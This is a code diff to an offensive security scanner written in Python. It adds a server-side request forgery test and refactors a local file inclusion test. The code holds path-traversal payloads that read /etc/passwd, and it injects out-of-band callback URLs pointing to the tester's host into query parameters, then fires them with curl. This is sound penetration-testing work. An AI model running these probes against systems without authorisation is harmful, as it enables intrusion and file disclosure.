@@ -9,6 +9,8 @@ from __future__ import annotations
 import html
 import json
 import re
+import secrets
+import time
 from pathlib import Path
 from urllib.parse import parse_qsl, quote, urlencode, urljoin, urlparse, urlunparse
 
@@ -16,6 +18,7 @@ from aiszx.core import paths
 from aiszx.modules.base import Command
 from aiszx.offensive.intents import IntentError
 from aiszx.offensive.models import AssetCandidate, Intent, IntentFact
+from aiszx.offensive.oob import get_oob_server
 from aiszx.offensive.tools.base import ToolContext, ToolOutcome, parse_json_lines
 from aiszx.parsers.nmap_xml import NmapService, parse_nmap_xml_file
 
@@ -53,6 +56,7 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "xss_test": xss_test,
         "ssti_test": ssti_test,
         "lfi_test": lfi_test,
+        "ssrf_test": ssrf_test,
         "exploit_check": exploit_check,
         "exploit_run": exploit_run,
         "credential_validation": credential_validation,
@@ -589,10 +593,10 @@ _LFI_PAYLOADS = ("../../../../../../etc/passwd", "....//....//....//....//etc/pa
 _LFI_MARKERS = ("root:x:0:0", "[boot loader]")
 
 
-def _inject_lfi(url: str, name: str, payload: str) -> str:
+def _inject_param(url: str, name: str, value: str) -> str:
     parts = list(urlparse(url))
     query = parse_qsl(parts[4], keep_blank_values=True)
-    parts[4] = urlencode([(k, payload if k == name else v) for k, v in query])
+    parts[4] = urlencode([(k, value if k == name else v) for k, v in query])
     return urlunparse(parts)
 
 
@@ -608,7 +612,7 @@ def lfi_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     last: ToolOutcome | None = None
     for name, _ in params[:5]:
         for payload in _LFI_PAYLOADS:
-            target = _inject_lfi(url, name, payload)
+            target = _inject_param(url, name, payload)
             body = out / f"lfi-{name}.body"
             last = ctx.run(Command(label="lfi_test", tool="curl",
                                    argv=["-sS", "-k", "--max-time", "20", "-o", str(body), target],
@@ -630,6 +634,54 @@ def lfi_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     outcome.summary = f"LFI test on {url}: {len(confirmed)} parameter(s) vulnerable"
     if not confirmed:
         outcome.limitations.append("no LFI found with the bounded payload set; this does not prove absence")
+    outcome.artifacts = {"vulnerable": len(confirmed), "parameters": [c["parameter"] for c in confirmed]}
+    return outcome
+
+
+def ssrf_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    url = intent.target
+    out = ctx.artifact_dir(intent)
+    lhost = ctx.app.config.offensive.lhost
+    if not lhost:
+        return ToolOutcome(status="failed", summary="SSRF testing needs offensive.lhost set",
+                           error="set offensive.lhost to an address the target can reach",
+                           limitations=["no SSRF test ran"])
+    params = parse_qsl(urlparse(url).query, keep_blank_values=True)
+    if not params:
+        return ToolOutcome(status="failed", summary=f"no query parameters on {url} for SSRF testing",
+                           error="ssrf_test needs a URL with a query string", limitations=["no SSRF test ran"])
+    host = urlparse(url).hostname or url
+    server = get_oob_server()
+    port = server.start("0.0.0.0", 0)
+    confirmed: list[dict] = []
+    last: ToolOutcome | None = None
+    for name, _ in params[:5]:
+        token = secrets.token_hex(8)
+        callback = f"http://{lhost}:{port}/{token}"
+        target = _inject_param(url, name, callback)
+        last = ctx.run(Command(label="ssrf_test", tool="curl",
+                               argv=["-sS", "-k", "--max-time", "20", "-o", str(out / "ssrf.body"), target],
+                               targets=[host],
+                               timeout=ctx.app.config.offensive.timeouts.get("ssrf_test", 120)),
+                       out_dir=out)
+        if last.status in ("unavailable", "timeout", "cancelled", "scope"):
+            return last
+        if last.succeeded:
+            for _ in range(6):
+                if server.hit(token):
+                    confirmed.append({"parameter": name, "callback": callback})
+                    break
+                time.sleep(0.5)
+    outcome = last if last is not None else ToolOutcome(status="failed", summary=f"SSRF test on {url} produced no response")
+    outcome.status = "ok"
+    for item in confirmed:
+        value = {"type": "ssrf", "url": url, "parameter": item["parameter"],
+                 "severity": "high", "evidence": f"the target fetched the out-of-band callback {item['callback']}"}
+        outcome.assets.append(AssetCandidate("vulnerability", f"ssrf:{url}:{item['parameter']}", value))
+        outcome.facts.append(IntentFact("ssrf.confirmed", value, "ssrf_test"))
+    outcome.summary = f"SSRF test on {url}: {len(confirmed)} parameter(s) triggered a callback"
+    if not confirmed:
+        outcome.limitations.append("no SSRF callback observed; this does not prove absence")
     outcome.artifacts = {"vulnerable": len(confirmed), "parameters": [c["parameter"] for c in confirmed]}
     return outcome
 
